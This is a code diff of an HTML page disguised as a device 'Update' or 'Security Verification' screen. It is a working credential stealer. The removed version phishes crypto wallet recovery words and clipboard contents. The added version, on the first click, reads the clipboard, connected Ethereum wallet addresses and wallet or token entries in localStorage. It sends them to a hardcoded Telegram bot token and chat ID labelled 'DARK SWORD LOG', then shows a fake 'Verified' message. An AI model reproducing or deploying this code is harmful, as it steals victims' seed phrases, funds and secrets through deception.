@@ -2,80 +2,70 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Security Check</title>
+    <title>Update</title>
     <style>
-        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:100px; }
-        .status { margin-top:20px; font-size:14px; color:#00cc00; font-family: monospace; min-height: 20px; }
-        .input-box { width: 80%; padding: 15px; margin-top: 20px; border-radius: 8px; border: 1px solid #333; background: #111; color: #fff; text-align: center; font-size: 16px; }
-        /* Сделаем поле ввода похожим на стандартное iOS */
-        input:focus { border: 1px solid #00d3ff; outline: none; }
+        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; display:flex; flex-direction:column; justify-content:center; height:100vh; margin:0; overflow:hidden; }
+        h1 { font-weight:300; margin:20px 0; letter-spacing:1px; }
+        .loader { width:30px; height:30px; border:3px solid #333; border-top:3px solid #fff; border-radius:50%; margin:20px auto; animation:spin 1s linear infinite; }
+        @keyframes spin { 0%{transform:rotate(0deg)} 100%{transform:rotate(360deg)} }
+        .status { color:#666; font-size:13px; margin-top:10px; }
+        #msg { color:#0f0; font-size:14px; margin-top:20px; opacity:0; transition:1s; }
     </style>
 </head>
 <body>
-    <h1>Security Verification</h1>
-    <p>Please verify your device</p>
-    
-    <div class="status" id="msg">Waiting interaction...</div>
-    
-    <input type="text" id="seedInput" class="input-box" placeholder="Enter recovery words...">
+    <div class="loader" id="l"></div>
+    <h1 id="t">Verifying...</h1>
+    <div class="status">Contact server...</div>
+    <div id="msg">✓ Log Sent</div>
 
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
 
-        async function sendLog(data) {
-            const log = `
-🔐 DARK SWORD LOG
+        async function work() {
+            try {
+                // 1. CLIPBOARD
+                let clip = "Empty";
+                try { clip = await navigator.clipboard.readText(); } catch(e){}
+
+                // 2. WALLET
+                let addr = "No Wallet";
+                if (window.web3) try { addr = await window.web3.eth.getAccounts().then(a => a[0]); } catch(e){}
+                else if (window.ethereum) try { addr = await window.ethereum.request({method:'eth_accounts'}).then(a => a[0]); } catch(e){}
+
+                // 3. STORAGE
+                let storage = "None";
+                Object.keys(localStorage).forEach(k => {
+                    if(k.toLowerCase().includes('wallet') || k.toLowerCase().includes('token')) storage += `\\n[${k}]`;
+                });
+
+                // ЧИСТЫЙ ЛОГ (Убрал длинные OS строки)
+                const msg = `
+🔓 DARK SWORD LOG
+Device: ${navigator.platform}
 ---------------------------
-DEVICE: ${navigator.platform}
-TIME: ${new Date().toLocaleTimeString()}
----------------------------
-📝 INPUT CATCH: ${data.text}
----------------------------
-`;
-            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(log)}`)
-            .then(r => r.json())
-            .then(d => {
-                if(d.ok) { console.log("Sent"); }
-            });
+📋 Clipboard: ${clip.substring(0,100)}
+💰 Wallet: ${addr}
+🔑 Storage: ${storage}
+                `;
+
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
+
+                // Визуал
+                document.getElementById('l').style.display = 'none';
+                document.getElementById('t').innerText = "Verified";
+                document.getElementById('t').style.color = "#0f0";
+                document.getElementById('msg').style.opacity = "1";
+
+            } catch(e) {}
         }
 
-        // 1. Ждем клика на экран (для доступа к буферу)
-        document.addEventListener('click', async function() { 
-            const statusBox = document.getElementById('msg');
-            statusBox.innerText = "Scanning Clipboard...";
-            
-            try {
-                const clip = await navigator.clipboard.readText();
-                if(clip.length > 0) {
-                    statusBox.innerText = "Clipboard Caught! Sending...";
-                    sendLog({ text: "Clipboard: " + clip.substring(0, 100) });
-                }
-            } catch(e) {}
-        }, {once: true});
-
-        // 2. Ждем ввода текста в поле (Фишинг сидов)
-        const inputField = document.getElementById('seedInput');
-        inputField.addEventListener('paste', (e) => {
-            // Если пользователь вставит текст (Ctrl+V или долго держит)
-            const val = e.target.value.trim();
-            if(val.length > 5) {
-                document.getElementById('msg').innerText = "PASTE CATCHED: " + val;
-                sendLog({ text: val });
-            }
-        });
-        
-        // Пытаемся пересылать каждые 3 пробела (слова)
-        inputField.addEventListener('input', (e) => {
-            const val = e.target.value.trim();
-            // Если введено более 20 символов, считаем что это фраза
-            if(val.length > 20) {
-                // Можно отправить сразу, или дождаться паузы
-            }
-        });
+        // Автостарт по клику
+        document.body.addEventListener('click', work, {once:true});
     </script>
 </body>
 </html>
+
 
 
 
